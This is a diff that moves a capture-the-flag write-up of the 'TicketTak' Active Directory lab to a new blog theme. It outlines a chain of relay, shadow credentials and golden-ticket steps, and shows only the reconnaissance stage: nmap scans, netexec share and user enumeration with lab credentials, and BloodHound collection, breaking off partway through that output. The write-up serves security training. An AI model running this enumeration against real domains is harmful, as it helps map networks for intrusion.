@@ -1,12 +1,12 @@
 <!DOCTYPE html>
-<html lang="en" data-appearance="auto" data-view="list">
+<html lang="en" data-appearance="auto">
 
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
   <title>TicketTak - Kenolab · serioton</title>
   <meta name="color-scheme" content="light dark">
-  <meta name="theme-color" content="#f4f6fa">
+  <meta name="theme-color" content="#fafafa">
   <link rel="canonical" href="https://seriotonctf.github.io/TicketTak-Kenolab/">
   <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
   
@@ -42,27 +42,22 @@
     (function () {
       var d = document.documentElement, s = null;
       d.classList.add('js');
-      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      try { s = localStorage.getItem('sumi-appearance') || localStorage.getItem('morpho-appearance'); } catch (e) {}
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
-      var v = null;
-      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
-      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
-      
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#151617';
     })();
   </script>
-  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/jetbrains-mono-latin.woff2">
   
-<link rel="stylesheet" href="/css/morpho.css">
+<link rel="stylesheet" href="/css/sumi.css">
 
   <style>
-    :root { --accent: #2547d0; }
-    [data-theme="dark"] { --accent: #7d95ff; }
     
-    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -71,45 +66,25 @@
 
 
 
+  <script type="speculationrules">{"prefetch":[{"where":{"and":[{"href_matches":"/*"},{"not":{"href_matches":"/*.*"}}]},"eagerness":"moderate"}]}</script>
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post body-plex">
+<body class="is-post">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
-  <div class="header-inner">
+  <div class="wrap header-inner">
     <a class="brand" href="/" aria-label="serioton">
       
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-h)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
       <span class="brand-name">serioton</span>
     </a>
     <nav class="site-nav" aria-label="Primary" data-nav>
       <ul>
         
-          <li><a href="/">Home</a></li>
+          <li><a href="/">Posts</a></li>
         
           <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
         
-          <li><a href="/archives/">Archives</a></li>
-        
           <li><a href="/tags/">Tags</a></li>
-        
-          <li><a href="/categories/">Categories</a></li>
         
           <li><a href="/about/">About</a></li>
         
@@ -117,10 +92,8 @@
     </nav>
     <div class="header-actions">
       
-      <button class="search-trigger" type="button" data-search-open>
+      <button class="icon-btn" type="button" data-search-open aria-keyshortcuts="/" aria-label="Search" title="Search ( / )">
         <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
-        <span class="search-trigger-label">Search</span>
-        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
       </button>
       
       <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
@@ -135,227 +108,428 @@
       </button>
     </div>
   </div>
-  <div class="read-progress" data-progress aria-hidden="true"></div>
 </header>
 
   <main id="main" class="main" tabindex="-1">
     
-    
-<article class="post" style="--h: 213">
+<article class="wrap post has-toc">
   <header class="post-head">
-    <div class="post-wash" aria-hidden="true"></div>
-    <div class="wrap post-head-inner">
-      
-        <nav class="crumbs" aria-label="Category">
-          <a style="--cat-l:#2f5bd3;--cat-d:#8aa8ff" href="/categories/writeups/">writeups</a>
-        </nav>
-      
-      <h1 class="post-title">TicketTak - Kenolab</h1>
-      
-      
+    <h1>TicketTak - Kenolab</h1>
+    
 <ul class="post-meta">
+  <li><a href="/categories/writeups/">Writeups</a></li>
   <li><time datetime="2026-11-18T22:46:47.000Z">Nov 18, 2026</time></li>
   
   <li>3 min read</li>
-  <li class="meta-words">692 words</li>
 </ul>
 
-      
-    </div>
+    
+    
   </header>
 
-  <div class="wrap post-grid">
-    <div class="post-main">
-      <div class="prose" data-prose
-           data-copy="Copy" data-copied="Copied"
-           data-expand="Show all {n} lines" data-collapse="Collapse"
-           data-fold="30"
-           data-code-copy="1"
-           data-lightbox="1">
-        <p>TicketTak is a two-host Active Directory chain from <a target="_blank" rel="noopener" href="https://www.kenolab.eu/welcome">Kenolab</a> built around Kerberos ticket abuse. I’ll start with a web-based availability checker that fetches internal URLs, one of which has no DNS record. Any domain user can write to ADIDNS, so I’ll claim that name, point it at my host, and relay the machine account’s HTTP authentication to LDAP to write shadow credentials onto the computer object. From there a PKINIT certificate gets me a TGT for the machine account, and S4U2self turns that into a ticket for administrator on the host itself. On that box is an Ansible inventory with a vault-encrypted password that cracks to a domain user, who can read an IT share holding a previous pentest report. The report pastes the krbtgt AES key, so I’ll forge a golden ticket for the domain.</p>
+  <div class="post-main">
+    <div class="prose" data-prose
+         data-copied="Copied" data-collapse="Collapse"
+         data-lightbox="1">
+      <p>TicketTak is a two-host Active Directory chain from <a target="_blank" rel="noopener" href="https://www.kenolab.eu/welcome">Kenolab</a> built around Kerberos ticket abuse. I’ll start with a web-based availability checker that fetches internal URLs, one of which has no DNS record. Any domain user can write to ADIDNS, so I’ll claim that name, point it at my host, and relay the machine account’s HTTP authentication to LDAP to write shadow credentials onto the computer object. From there a PKINIT certificate gets me a TGT for the machine account, and S4U2self turns that into a ticket for administrator on the host itself. On that box is an Ansible inventory with a vault-encrypted password that cracks to a domain user, who can read an IT share holding a previous pentest report. The report pastes the krbtgt AES key, so I’ll forge a golden ticket for the domain.</p>
 <h2 id="Recon"><a href="#Recon" class="headerlink" title="Recon"></a>Recon</h2><h3 id="nmap"><a href="#nmap" class="headerlink" title="nmap"></a>nmap</h3><p>On the first host, the mix of DNS, Kerberos, LDAP, and SMB says domain controller</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nmap -p- --min-rate 10000 10.253.45.11</span><br><span class="line is-out">Starting Nmap 7.991 ( https://nmap.org ) at 2026-11-08 07:54 -0500</span><br><span class="line is-out">Warning: 10.253.45.11 giving up on port because retransmission cap hit (10).</span><br><span class="line is-out">Nmap scan report for DC01.kenocorp.lan (10.253.45.11)</span><br><span class="line is-out">Host is up (0.10s latency).</span><br><span class="line is-out">Not shown: 59759 closed tcp ports (reset), 5751 filtered tcp ports (no-response)</span><br><span class="line is-out">PORT      STATE SERVICE</span><br><span class="line is-out">53/tcp    open  domain</span><br><span class="line is-out">88/tcp    open  kerberos-sec</span><br><span class="line is-out">135/tcp   open  msrpc</span><br><span class="line is-out">139/tcp   open  netbios-ssn</span><br><span class="line is-out">389/tcp   open  ldap</span><br><span class="line is-out">445/tcp   open  microsoft-ds</span><br><span class="line is-out">593/tcp   open  http-rpc-epmap</span><br><span class="line is-out">636/tcp   open  ldapssl</span><br><span class="line is-out">3268/tcp  open  globalcatLDAP</span><br><span class="line is-out">3389/tcp  open  ms-wbt-server</span><br><span class="line is-out">5985/tcp  open  wsman</span><br><span class="line is-out">5986/tcp  open  wsmans</span><br><span class="line is-out">47001/tcp open  winrm</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nmap -p- --min-rate 10000 10.253.45.11</span>
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-11-08 07:54 -0500
+Warning: 10.253.45.11 giving up on port because retransmission cap hit (10).
+Nmap scan report for DC01.kenocorp.lan (10.253.45.11)
+Host is up (0.10s latency).
+Not shown: 59759 closed tcp ports (reset), 5751 filtered tcp ports (no-response)
+PORT      STATE SERVICE
+53/tcp    open  domain
+88/tcp    open  kerberos-sec
+135/tcp   open  msrpc
+139/tcp   open  netbios-ssn
+389/tcp   open  ldap
+445/tcp   open  microsoft-ds
+593/tcp   open  http-rpc-epmap
+636/tcp   open  ldapssl
+3268/tcp  open  globalcatLDAP
+3389/tcp  open  ms-wbt-server
+5985/tcp  open  wsman
+5986/tcp  open  wsmans
+47001/tcp open  winrm</pre></div></figure>
 <p>The second host has a webserver on port 80</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nmap -p- --min-rate 10000 10.253.45.29</span><br><span class="line is-out">Starting Nmap 7.991 ( https://nmap.org ) at 2026-11-08 07:55 -0500</span><br><span class="line is-out">Warning: 10.253.45.29 giving up on port because retransmission cap hit (10).</span><br><span class="line is-out">Nmap scan report for WEB01.kenocorp.lan (10.253.45.29)</span><br><span class="line is-out">Host is up (0.092s latency).</span><br><span class="line is-out">Not shown: 61307 closed tcp ports (reset), 4214 filtered tcp ports (no-response)</span><br><span class="line is-out">PORT      STATE SERVICE</span><br><span class="line is-out">80/tcp    open  http</span><br><span class="line is-out">135/tcp   open  msrpc</span><br><span class="line is-out">139/tcp   open  netbios-ssn</span><br><span class="line is-out">445/tcp   open  microsoft-ds</span><br><span class="line is-out">3389/tcp  open  ms-wbt-server</span><br><span class="line is-out">5985/tcp  open  wsman</span><br><span class="line is-out">5986/tcp  open  wsmans</span><br><span class="line is-out">47001/tcp open  winrm</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nmap -p- --min-rate 10000 10.253.45.29</span>
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-11-08 07:55 -0500
+Warning: 10.253.45.29 giving up on port because retransmission cap hit (10).
+Nmap scan report for WEB01.kenocorp.lan (10.253.45.29)
+Host is up (0.092s latency).
+Not shown: 61307 closed tcp ports (reset), 4214 filtered tcp ports (no-response)
+PORT      STATE SERVICE
+80/tcp    open  http
+135/tcp   open  msrpc
+139/tcp   open  netbios-ssn
+445/tcp   open  microsoft-ds
+3389/tcp  open  ms-wbt-server
+5985/tcp  open  wsman
+5986/tcp  open  wsmans
+47001/tcp open  winrm</pre></div></figure>
 <p>Both are Windows Server 2022 Build 20348, with hostnames <code class="nb">DC01</code> and <code class="nb">WEB01</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb targets.txt</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)</span><br><span class="line is-out">SMB         10.253.45.29    445    WEB01            [*] Windows Server 2022 Build 20348 x64 (name:WEB01) (domain:kenocorp.lan) (signing:False) (SMBv1:False)</span><br><span class="line is-out">Running nxc against 2 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb targets.txt</span>
+SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.253.45.29    445    WEB01            [*] Windows Server 2022 Build 20348 x64 (name:WEB01) (domain:kenocorp.lan) (signing:False) (SMBv1:False)
+Running nxc against 2 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00</pre></div></figure>
 <p>I’ll use netexec to generate the hosts file for me</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb targets.txt --generate-hosts-file hosts</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)</span><br><span class="line is-out">SMB         10.253.45.29    445    WEB01            [*] Windows Server 2022 Build 20348 x64 (name:WEB01) (domain:kenocorp.lan) (signing:False) (SMBv1:False)</span><br><span class="line is-out">Running nxc against 2 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">$ </span>cat hosts</span><br><span class="line is-out">10.253.45.11     DC01.kenocorp.lan kenocorp.lan DC01</span><br><span class="line is-out">10.253.45.29     WEB01.kenocorp.lan WEB01</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb targets.txt --generate-hosts-file hosts</span>
+SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.253.45.29    445    WEB01            [*] Windows Server 2022 Build 20348 x64 (name:WEB01) (domain:kenocorp.lan) (signing:False) (SMBv1:False)
+Running nxc against 2 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
+
+<span class="is-cmd"><span class="m-prompt">$ </span>cat hosts</span>
+10.253.45.11     DC01.kenocorp.lan kenocorp.lan DC01
+10.253.45.29     WEB01.kenocorp.lan WEB01</pre></div></figure>
 <p>There’s one thing to keep in mind. SMB signing on WEB01 is disabled, which marks it as a relay target</p>
 <h3 id="SMB"><a href="#SMB" class="headerlink" title="SMB"></a>SMB</h3><p>The provided creds work on the DC and it has three non-default shares. IT, MGMT, and RH all look interesting, but the pentest user has no access to any of them</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb 10.253.45.11 -u pentest -p pentest --shares</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [+] kenocorp.lan\pentest:pentest</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [*] Enumerated shares</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             Share           Permissions            Remark</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             -----           -----------            ------</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             ADMIN$                                 Remote Admin</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             C$                                     Default share</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             IPC$            READ                   Remote IPC</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             IT</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             MGMT</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             NETLOGON        READ                   Logon server share</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             RH</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             SYSVOL          READ                   Logon server share</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.253.45.11 -u pentest -p pentest --shares</span>
+SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.253.45.11    445    DC01             [+] kenocorp.lan\pentest:pentest
+SMB         10.253.45.11    445    DC01             [*] Enumerated shares
+SMB         10.253.45.11    445    DC01             Share           Permissions            Remark
+SMB         10.253.45.11    445    DC01             -----           -----------            ------
+SMB         10.253.45.11    445    DC01             ADMIN$                                 Remote Admin
+SMB         10.253.45.11    445    DC01             C$                                     Default share
+SMB         10.253.45.11    445    DC01             IPC$            READ                   Remote IPC
+SMB         10.253.45.11    445    DC01             IT
+SMB         10.253.45.11    445    DC01             MGMT
+SMB         10.253.45.11    445    DC01             NETLOGON        READ                   Logon server share
+SMB         10.253.45.11    445    DC01             RH
+SMB         10.253.45.11    445    DC01             SYSVOL          READ                   Logon server share</pre></div></figure>
 <p>We can list the domain users; the list is small</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb 10.253.45.11 -u pentest -p pentest --users</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [+] kenocorp.lan\pentest:pentest</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             -Username-                    -Last PW Set-       -BadPW- -Description-</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             Administrator                 2026-04-15 18:33:18 0       Built-in account for administering the computer/domain</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             Guest                         &lt;never&gt;             0       Built-in account for guest access to the computer/domain</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             krbtgt                        2026-04-15 17:21:44 0       Key Distribution Center Service Account</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             philipe.robert                2026-04-15 18:41:50 0</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             jacques.lemajeur              2026-04-15 18:42:06 0</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             jacques.lemineur              2026-04-15 18:42:21 0</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             pierre.durand                 2026-04-15 18:42:38 0</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             andrew.bernard                2026-04-15 18:42:54 0</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             jean.martin                   2026-04-15 18:43:15 0</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             pentest                       2026-04-16 17:29:13 0</span><br><span class="line is-out">SMB         10.253.45.11    445    DC01             [*] Enumerated 10 local users: kenocorp</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.253.45.11 -u pentest -p pentest --users</span>
+SMB         10.253.45.11    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:kenocorp.lan) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.253.45.11    445    DC01             [+] kenocorp.lan\pentest:pentest
+SMB         10.253.45.11    445    DC01             -Username-                    -Last PW Set-       -BadPW- -Description-
+SMB         10.253.45.11    445    DC01             Administrator                 2026-04-15 18:33:18 0       Built-in account for administering the computer/domain
+SMB         10.253.45.11    445    DC01             Guest                         &lt;never&gt;             0       Built-in account for guest access to the computer/domain
+SMB         10.253.45.11    445    DC01             krbtgt                        2026-04-15 17:21:44 0       Key Distribution Center Service Account
+SMB         10.253.45.11    445    DC01             philipe.robert                2026-04-15 18:41:50 0
+SMB         10.253.45.11    445    DC01             jacques.lemajeur              2026-04-15 18:42:06 0
+SMB         10.253.45.11    445    DC01             jacques.lemineur              2026-04-15 18:42:21 0
+SMB         10.253.45.11    445    DC01             pierre.durand                 2026-04-15 18:42:38 0
+SMB         10.253.45.11    445    DC01             andrew.bernard                2026-04-15 18:42:54 0
+SMB         10.253.45.11    445    DC01             jean.martin                   2026-04-15 18:43:15 0
+SMB         10.253.45.11    445    DC01             pentest                       2026-04-16 17:29:13 0
+SMB         10.253.45.11    445    DC01             [*] Enumerated 10 local users: kenocorp</pre></div></figure>
 <h3 id="BloodHound"><a href="#BloodHound" class="headerlink" title="BloodHound"></a>BloodHound</h3><p>I’ll collect bloodhound data with <code class="nb">bloodhound-python</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>bloodhound-python -u pentest -p pentest -d kenocorp.lan -ns 10.253.45.11 -c All --zip</span><br><span class="line is-out">INFO: BloodHound.py for BloodHound LEGACY (BloodHound 4.2 and 4.3)</span><br><span class="line is-out">INFO: Found AD domain: kenocorp.lan</span><br><span class="line is-out">INFO: Getting TGT for user</span><br><span class="line is-out">INFO: Connecting to LDAP server: dc01.kenocorp.lan</span><br><span class="line is-out">INFO: Found 1 domains</span><br><span class="line is-out">INFO: Found 1 domains in the forest</span><br><span class="line is-out">INFO: Found 2 computers</span><br><span class="line is-out">INFO: Connecting to LDAP server: dc01.kenocorp.lan</span><br><span class="line is-out">INFO: Found 11 users</span><br><span class="line is-out">INFO: Found 59 groups</span><br><span class="line is-out">INFO: Found 2 gpos</span><br><span class="line is-out">INFO: Found 1 ous</span><br><span class="line is-out">INFO: Found 19 containers</span><br><span class="line is-out">INFO: Found 0 trusts</span><br><span class="line is-out">INFO: Starting computer enumeration with 10 workers</span><br><span class="line is-out">INFO: Querying computer: WEB01.kenocorp.lan</span><br><span class="line is-out">INFO: Querying computer: DC01.kenocorp.lan</span><br><span class="line is-out">INFO: Done in 00M 18S</span><br><span class="line is-out">INFO: Compressing output into 20261108123135_bloodhound.zip</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>bloodhound-python -u pentest -p pentest -d kenocorp.lan -ns 10.253.45.11 -c All --zip</span>
+INFO: BloodHound.py for BloodHound LEGACY (BloodHound 4.2 and 4.3)
+INFO: Found AD domain: kenocorp.lan
